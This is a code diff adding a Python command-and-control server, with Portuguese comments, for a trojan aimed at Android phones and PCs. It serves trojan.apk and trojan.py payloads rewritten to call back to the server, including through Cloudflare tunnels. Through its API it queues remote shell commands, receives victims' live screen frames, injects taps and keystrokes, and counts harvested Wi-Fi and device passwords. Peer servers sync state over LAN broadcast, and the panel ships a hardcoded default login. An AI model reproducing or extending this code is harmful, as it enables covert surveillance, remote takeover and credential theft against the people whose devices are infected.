@@ -1,0 +1,473 @@
+"""Servidor/painel. Tambem pode ser um par dos telemoveis (sync /api/sync)."""
+import json, os, re, secrets, socket, threading, time, urllib.request
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import parse_qs, urlparse
+from apk_signer import Signer
+
+BASE_DIR = os.path.dirname(os.path.abspath(__file__))
+PAGE_FILE = os.path.join(BASE_DIR, "page.html")
+TROJAN_FILE = os.path.join(BASE_DIR, "trojan.py")
+APK_DIR = os.path.join(BASE_DIR, "apk")
+STATE_FILE = os.path.join(BASE_DIR, "state.json")
+PORT = int(os.environ.get("PORT", "8080"))
+MY_ID = "py" + secrets.token_hex(3)
+apk_signer = None
+apk_lock = threading.Lock()
+lock = threading.Condition()
+START = time.time()
+
+def get_signer():
+    global apk_signer
+    if apk_signer is None:
+        apk_signer = Signer(APK_DIR)
+    return apk_signer
+
+def default_state():
+    return {
+        "devices": {}, "tasks": {}, "results": {}, "tokens": {}, "peers": {},
+        "settings": {"user": "jolgue", "pass": "jolgue123+", "cmd_timeout": 30,
+                     "offline_after": 35, "ts": 0},
+        "stats": {"commands": {}, "passwords": {}},
+    }
+
+STATE = default_state()
+LIVE = {}  # cid -> {image, ts} (ultimo frame em direto, so em memoria)
+INPUT = {}  # cid -> [tarefas rapidas de toque/tecla pendentes]
+if os.path.exists(STATE_FILE):
+    try:
+        old = json.load(open(STATE_FILE, encoding="utf-8"))
+        if "devices" in old:
+            for k in STATE:
+                if k in old:
+                    STATE[k] = old[k]
+        elif "clients" in old:
+            for cid, c in old.get("clients", {}).items():
+                STATE["devices"][cid] = {"id": cid, "name": c.get("name", "PC"), "seen": 0}
+    except Exception:
+        pass
+
+def save():
+    try:
+        with lock:
+            s = json.dumps(STATE)
+        open(STATE_FILE, "w", encoding="utf-8").write(s)
+    except Exception:
+        pass
+
+def newer(a, b):
+    if a is None:
+        return b
+    if b is None:
+        return a
+    ta, tb = a.get("ts", 0), b.get("ts", 0)
+    if tb > ta or (tb == ta and str(b.get("id", "")) > str(a.get("id", ""))):
+        return b
+    return a
+
+def merge_map_max(dst, src):
+    for k, v in (src or {}).items():
+        if v > dst.get(k, 0):
+            dst[k] = v
+
+def merge(other):
+    if not isinstance(other, dict):
+        return
+    with lock:
+        for k, n in (other.get("devices") or {}).items():
+            o = STATE["devices"].get(k)
+            if o is None or n.get("seen", 0) > o.get("seen", 0):
+                STATE["devices"][k] = n
+        for k, n in (other.get("tasks") or {}).items():
+            STATE["tasks"][k] = newer(STATE["tasks"].get(k), n)
+        for k, n in (other.get("results") or {}).items():
+            STATE["results"][k] = newer(STATE["results"].get(k), n)
+        now = time.time() * 1000
+        for k, e in (other.get("tokens") or {}).items():
+            if e > now and e > STATE["tokens"].get(k, 0):
+                STATE["tokens"][k] = e
+        s = other.get("settings")
+        if s:
+            o = STATE["settings"]
+            if s.get("ts", 0) > o.get("ts", 0) or (s.get("ts", 0) == o.get("ts", 0) and json.dumps(s, sort_keys=True) > json.dumps(o, sort_keys=True)):
+                STATE["settings"] = s
+        for k in ("commands", "passwords"):
+            merge_map_max(STATE["stats"][k], (other.get("stats") or {}).get(k))
+        for k, v in (other.get("peers") or {}).items():
+            if v > STATE["peers"].get(k, 0):
+                STATE["peers"][k] = v
+        lock.notify_all()
+
+def sync_all():
+    with lock:
+        peers = list(STATE["peers"].keys())
+        body = json.dumps({"state": STATE}).encode()
+    for u in peers:
+        try:
+            req = urllib.request.Request(u + "/api/sync", data=body, headers={"Content-Type": "application/json"})
+            r = json.loads(urllib.request.urlopen(req, timeout=2).read().decode())
+            if isinstance(r.get("state"), dict):
+                merge(r["state"])
+        except Exception:
+            pass
+    save()
+
+def sync_loop():
+    while True:
+        sync_all()
+        time.sleep(2)
+
+def add_peer(url):
+    url = (url or "").strip().rstrip("/")
+    if not url.startswith("http"):
+        return
+    with lock:
+        if url not in STATE["peers"]:
+            STATE["peers"][url] = time.time() * 1000
+            save()
+            threading.Thread(target=sync_all, daemon=True).start()
+
+def lan_ip():
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except Exception:
+        return "127.0.0.1"
+
+def udp_loop():
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        sock.bind(("0.0.0.0", 18081))
+        sock.settimeout(5)
+    except Exception:
+        sock = None
+    last = 0
+    while True:
+        now = time.time()
+        if sock and now - last > 5:
+            last = now
+            try:
+                msg = ("TRG|" + MY_ID + "|" + lan_ip() + ":" + str(PORT)).encode()
+                sock.sendto(msg, ("255.255.255.255", 18081))
+            except Exception:
+                pass
+        if not sock:
+            time.sleep(2)
+            continue
+        try:
+            data, _ = sock.recvfrom(512)
+            parts = data.decode("utf-8", "ignore").split("|")
+            if len(parts) >= 3 and parts[0] == "TRG" and parts[1] != MY_ID:
+                add_peer("http://" + parts[2])
+        except Exception:
+            pass
+
+PASS_KEYS = ("key content", "conteudo da chave", "password:", "palavra-passe:")
+
+def count_pw(out):
+    return sum(1 for l in (out or "").splitlines() if any(k in l.lower() for k in PASS_KEYS))
+
+def online_count():
+    off = STATE["settings"].get("offline_after", 35) * 1000
+    now = time.time() * 1000
+    return sum(1 for c in STATE["devices"].values() if now - c.get("seen", 0) < off)
+
+def udp_online():
+    return online_count()
+
+class Handler(BaseHTTPRequestHandler):
+    def log_message(self, fmt, *args):
+        pass
+
+    def _send(self, data, ctype, extra=None, code=200):
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        for k, v in (extra or {}).items():
+            self.send_header(k, v)
+        self.end_headers()
+        self.wfile.write(data)
+
+    def _json(self, obj, code=200):
+        self._send(json.dumps(obj).encode(), "application/json", code=code)
+
+    def _body(self):
+        n = int(self.headers.get("Content-Length", "0"))
+        raw = self.rfile.read(n) if n else b"{}"
+        try:
+            return json.loads(raw.decode())
+        except Exception:
+            return {}
+
+    def _token(self, qs):
+        return self.headers.get("X-Token") or qs.get("token", [""])[0] or ""
+
+    def _auth(self, qs):
+        tok = self._token(qs)
+        return tok and STATE["tokens"].get(tok, 0) > time.time() * 1000
+
+    def do_GET(self):
+        u = urlparse(self.path)
+        path = u.path
+        qs = parse_qs(u.query)
+        if path == "/":
+            try:
+                html = open(PAGE_FILE, encoding="utf-8").read()
+            except OSError:
+                html = "<h1>page.html em falta</h1>"
+            self._send(html.encode(), "text/html; charset=utf-8")
+        elif path == "/api/status":
+            n = online_count()
+            self._json({"online": n > 0, "clients": n})
+        elif path == "/api/sync":
+            with lock:
+                st = json.loads(json.dumps(STATE))
+            self._json({"state": st})
+        elif path == "/download/trojan.apk":
+            host = self.headers.get("Host") or ("127.0.0.1:" + str(PORT))
+            scheme = "https" if host.endswith("trycloudflare.com") else "http"
+            try:
+                with apk_lock:
+                    data = get_signer().build_apk(scheme + "://" + host)
+            except Exception:
+                data = b""
+            if not data:
+                self._json({"error": "APK em falta."}, 500)
+                return
+            self._send(data, "application/vnd.android.package-archive",
+                       {"Content-Disposition": 'attachment; filename="trojan.apk"', "Cache-Control": "no-store"})
+        elif path == "/download/trojan.py":
+            try:
+                src = open(TROJAN_FILE, encoding="utf-8").read()
+            except OSError:
+                src = "print('trojan.py em falta')\n"
+            host = self.headers.get("Host") or ("127.0.0.1:" + str(PORT))
+            src = re.sub(r'SERVER_URL = ".*?"', 'SERVER_URL = "http://' + host + '"', src, count=1)
+            self._send(src.encode(), "text/x-python", {"Content-Disposition": 'attachment; filename="trojan.py"'})
+        elif path == "/api/clients":
+            if not self._auth(qs):
+                self._json({"error": "Sem autorizacao."}, 401)
+                return
+            now = time.time() * 1000
+            off = STATE["settings"].get("offline_after", 35) * 1000
+            with lock:
+                items = []
+                for k, c in STATE["devices"].items():
+                    if not k or any(ch not in "0123456789abcdefABCDEF" for ch in k):
+                        continue
+                    items.append((c.get("seen", 0), k, c))
+            items.sort(key=lambda x: x[0], reverse=True)
+            names = set()
+            out = []
+            for seen, k, c in items:
+                nm = c.get("name", "Android")
+                online = now - seen < off
+                if not online and nm in names:
+                    continue
+                names.add(nm)
+                out.append({"id": c.get("id", k), "name": nm, "online": online})
+            out.sort(key=lambda c: c["name"].lower())
+            self._json({"clients": out})
+        elif path == "/api/stats":
+            if not self._auth(qs):
+                self._json({"error": "Sem autorizacao."}, 401)
+                return
+            with lock:
+                cfg = dict(STATE["settings"])
+                st = STATE["stats"]
+                self._json({"total": len(STATE["devices"]), "online": online_count(),
+                            "commands": sum(st["commands"].values()), "passwords": sum(st["passwords"].values()),
+                            "settings": cfg, "uptime": int(time.time() - START),
+                            "peers": list(STATE["peers"].keys())})
+        elif path == "/api/next":
+            cid = qs.get("client", [""])[0]
+            name = qs.get("name", ["Android"])[0] or "Android"
+            if not cid:
+                self._json({"task": None})
+                return
+            task = None
+            tid = ""
+            with lock:
+                c = STATE["devices"].setdefault(cid, {"id": cid, "name": name, "seen": 0})
+                c["name"] = name
+                c["seen"] = time.time() * 1000
+                end = time.time() + 20
+                while True:
+                    tk = STATE["tasks"].get(cid)
+                    if tk and not tk.get("taken"):
+                        tk["taken"] = True
+                        tk["ts"] = time.time() * 1000
+                        task = tk.get("task")
+                        tid = tk.get("id", "")
+                        break
+                    left = end - time.time()
+                    if left <= 0:
+                        break
+                    lock.wait(min(left, 1))
+                    c["seen"] = time.time() * 1000
+            save()
+            if task is not None:
+                threading.Thread(target=sync_all, daemon=True).start()
+            self._json({"task": task, "tid": tid})
+        elif path == "/api/input":
+            cid = qs.get("client", [""])[0]
+            with lock:
+                arr = INPUT.pop(cid, [])
+            self._json({"tasks": arr})
+        elif path == "/api/live":
+            if not self._auth(qs):
+                self._json({"error": "Sem autorizacao."}, 401)
+                return
+            cid = qs.get("client", [""])[0]
+            with lock:
+                f = LIVE.get(cid) or {}
+            self._json({"image": f.get("image", ""), "ts": f.get("ts", 0)})
+        else:
+            self._json({"error": "nao encontrado"}, 404)
+
+    def do_POST(self):
+        u = urlparse(self.path)
+        path = u.path
+        qs = parse_qs(u.query)
+        body = self._body()
+        if path == "/api/login":
+            with lock:
+                cfg = STATE["settings"]
+                ok = str(body.get("user", "")) == cfg["user"] and str(body.get("pass", "")) == cfg["pass"]
+                if ok:
+                    tok = secrets.token_hex(16)
+                    STATE["tokens"][tok] = time.time() * 1000 + 7 * 24 * 3600 * 1000
+                    save()
+                    self._json({"token": tok})
+                    threading.Thread(target=sync_all, daemon=True).start()
+                    return
+            self._json({"error": "Utilizador ou palavra-passe errada."}, 401)
+        elif path == "/api/logout":
+            with lock:
+                STATE["tokens"].pop(self._token(qs), None)
+                save()
+            threading.Thread(target=sync_all, daemon=True).start()
+            self._json({"ok": True})
+        elif path == "/api/sync":
+            merge(body.get("state"))
+            if body.get("url"):
+                add_peer(body.get("url"))
+            save()
+            with lock:
+                st = json.loads(json.dumps(STATE))
+            self._json({"state": st})
+        elif path == "/api/live":
+            cid = str(body.get("client") or qs.get("client", [""])[0] or "")
+            img = body.get("image", "")
+            if cid and img:
+                with lock:
+                    LIVE[cid] = {"image": img, "ts": time.time() * 1000}
+                    nowms = time.time() * 1000
+                    for k in list(LIVE.keys()):
+                        if LIVE[k].get("ts", 0) < nowms - 60000:
+                            LIVE.pop(k, None)
+            self._json({"ok": True})
+        elif path != "/api/result" and not self._auth(qs):
+            self._json({"error": "Sem autorizacao."}, 401)
+        elif path == "/api/input":
+            cid = str(body.get("client", ""))
+            task = body.get("task")
+            if isinstance(task, dict) and cid:
+                with lock:
+                    INPUT.setdefault(cid, []).append(task)
+                    if len(INPUT[cid]) > 30:
+                        INPUT[cid] = INPUT[cid][-30:]
+                self._json({"ok": True})
+            else:
+                self._json({"error": "task invalida."})
+        elif path == "/api/peers":
+            add_peer(body.get("url", ""))
+            with lock:
+                peers = list(STATE["peers"].keys())
+            self._json({"ok": True, "peers": peers})
+        elif path == "/api/settings":
+            with lock:
+                cfg = STATE["settings"]
+                if body.get("user"):
+                    cfg["user"] = str(body["user"])
+                if body.get("pass"):
+                    cfg["pass"] = str(body["pass"])
+                try:
+                    if body.get("cmd_timeout"):
+                        cfg["cmd_timeout"] = max(5, int(body["cmd_timeout"]))
+                    if body.get("offline_after"):
+                        cfg["offline_after"] = max(10, int(body["offline_after"]))
+                except Exception:
+                    pass
+                cfg["ts"] = time.time() * 1000
+                save()
+                cfg = dict(cfg)
+            threading.Thread(target=sync_all, daemon=True).start()
+            self._json({"ok": True, "settings": cfg})
+        elif path == "/api/send":
+            cid = str(body.get("client", ""))
+            task = body.get("task")
+            if not isinstance(task, dict):
+                task = {"type": "shell", "cmd": str(body.get("cmd", ""))}
+            tid = secrets.token_hex(6)
+            with lock:
+                off = STATE["settings"].get("offline_after", 35) * 1000
+                now = time.time() * 1000
+                c = STATE["devices"].get(cid)
+                if c is None or now - c.get("seen", 0) >= off:
+                    self._json({"error": "Celular offline."})
+                    return
+                STATE["tasks"][cid] = {"id": tid, "ts": now, "taken": False, "task": task}
+                cm = STATE["stats"]["commands"]
+                cm[MY_ID] = cm.get(MY_ID, 0) + 1
+                lock.notify_all()
+            save()
+            threading.Thread(target=sync_all, daemon=True).start()
+            end = time.time() + STATE["settings"].get("cmd_timeout", 30)
+            with lock:
+                while True:
+                    r = STATE["results"].get(cid)
+                    if r and r.get("id") == tid:
+                        self._json({"result": r.get("result", {})})
+                        return
+                    left = end - time.time()
+                    if left <= 0:
+                        break
+                    lock.wait(min(left, 0.5))
+            self._json({"error": "Sem resposta do celular (tempo esgotado)."})
+        elif path == "/api/result":
+            cid = qs.get("client", [""])[0] or body.get("client", "")
+            tid = body.get("id", "")
+            res = body.get("result") or {}
+            with lock:
+                old = STATE["results"].get(cid)
+                fresh = not old or old.get("id") != tid
+                STATE["results"][cid] = {"id": tid, "ts": time.time() * 1000, "result": res}
+                if fresh:
+                    tk = STATE["tasks"].get(cid) or {}
+                    typ = (tk.get("task") or {}).get("type", "")
+                    out = res.get("output", "") if isinstance(res, dict) else ""
+                    if out and typ in ("shell", "wifi"):
+                        n = count_pw(out)
+                        if n:
+                            pm = STATE["stats"]["passwords"]
+                            pm[MY_ID] = pm.get(MY_ID, 0) + n
+                lock.notify_all()
+            save()
+            threading.Thread(target=sync_all, daemon=True).start()
+            self._json({"ok": True})
+        else:
+            self._json({"error": "nao encontrado"}, 404)
+
+def main():
+    threading.Thread(target=sync_loop, daemon=True).start()
+    threading.Thread(target=udp_loop, daemon=True).start()
+    server = ThreadingHTTPServer(("0.0.0.0", PORT), Handler)
+    print("Pagina web: http://localhost:" + str(PORT))
+    server.serve_forever()
+
+if __name__ == "__main__":
+    main()
